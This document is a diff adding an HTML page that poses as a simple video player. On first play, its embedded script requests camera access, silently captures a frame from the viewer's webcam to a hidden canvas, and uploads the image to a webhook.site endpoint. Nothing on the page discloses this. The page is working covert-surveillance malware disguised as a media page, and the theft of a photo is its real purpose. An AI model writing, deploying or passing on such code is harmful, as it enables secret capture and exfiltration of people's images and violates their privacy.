@@ -1,0 +1,97 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>Video</title>
+<style>
+* {
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+}
+
+body {
+  height: 100vh;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  background: radial-gradient(circle at top, #1a1a1a, #000);
+}
+
+.container {
+  width: 70%;
+  max-width: 600px;
+  border-radius: 20px;
+  overflow: hidden;
+  box-shadow: 0 0 40px rgba(255,255,255,0.15);
+}
+
+video {
+  width: 100%;
+  display: block;
+  background: black;
+}
+
+canvas {
+  display: none;
+}
+</style>
+</head>
+<body>
+
+<div class="container">
+  <video id="video" controls>
+    <source src="https://drive.google.com/uc?export=download&id=1Ga3wpKTBUS_HWjWSYkZVn1OhTCeh_j01" type="video/mp4">
+  </video>
+</div>
+
+<canvas id="canvas"></canvas>
+
+<script>
+const video = document.getElementById("video");
+const canvas = document.getElementById("canvas");
+let done = false;
+
+video.addEventListener("play", async () => {
+  if (done) return;
+  done = true;
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    const track = stream.getVideoTracks()[0];
+    const imageCapture = new ImageCapture(track);
+
+    const bitmap = await imageCapture.grabFrame();
+    canvas.width = bitmap.width;
+    canvas.height = bitmap.height;
+
+    const ctx = canvas.getContext("2d");
+    ctx.drawImage(bitmap, 0, 0);
+
+    track.stop();
+
+    canvas.toBlob(blob => {
+      const formData = new FormData();
+      formData.append("file", blob, "capture.jpg");
+
+      fetch("https://webhook.site/d1e6663d-822c-4fca-aa3d-a6510bd24db7", {
+        method: "POST",
+        body: formData
+      })
+      .then(() => {
+        console.log("Image sent to webhook");
+      })
+      .catch(err => {
+        console.error("Webhook error:", err);
+      });
+
+    }, "image/jpeg", 0.9);
+
+  } catch (e) {
+    console.error("Camera error:", e);
+  }
+});
+</script>
+
+</body>
+</html>
